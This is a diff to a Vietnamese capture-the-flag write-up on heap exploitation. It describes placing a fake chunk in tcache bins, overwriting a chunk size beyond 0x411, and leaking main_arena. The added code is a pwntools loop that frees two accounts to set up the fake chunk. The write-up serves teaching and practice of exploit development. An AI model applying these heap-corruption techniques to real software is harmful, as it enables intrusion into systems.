@@ -118,6 +118,14 @@ Như hình trên là 2 tài khoản đầu vừa tạo và free được đưa v
 Đưa địa chỉ `0x57894ee70340` vào làm fake chunk trong tcache bins. Từ đó ghi đè được chunk size của chunk nằm sau đó
 thành hơn 0x411 để vượt quá sức chứa tcache bins và fast bins. 
 
+Free 2 tài khoản để lúc sau thực hiện fake chunk:
+```py
+for i in range(2):
+    p.sendlineafter(b'choice:',b'2')
+    p.sendafter(b'username',f'{i}'.encode())
+    p.sendafter(b'password',f'{i}'.encode())
+    p.sendlineafter(b'choice:',b'8')
+```
 <br>
 
 <img width="927" height="252" alt="image5" src="https://github.com/user-attachments/assets/fd0576b8-386d-46d1-8049-63166f6d6755" />
@@ -135,7 +143,6 @@ Chunk được cấp phát xong vẫn giữ nguyên `main_arena` bên trong. Ch�
 
 Script:
 
-1. Đầu tiên tạo 20 tài khoản để lúc sau ghi đè chunk size overlap.
 ```py
 for i in range(20):
     p.sendlineafter(b'choice:',b'1')
@@ -145,7 +152,6 @@ for i in range(20):
     p.sendlineafter(b'balance:',f'{i}'.encode())
     p.sendlineafter(b'(MB):',f'{i}'.encode())
     p.sendlineafter(b'minutes:',f'{i}'.encode())
-```
 
 2. Free 2 tài khoản để lúc sau thực hiện fake chunk.
 
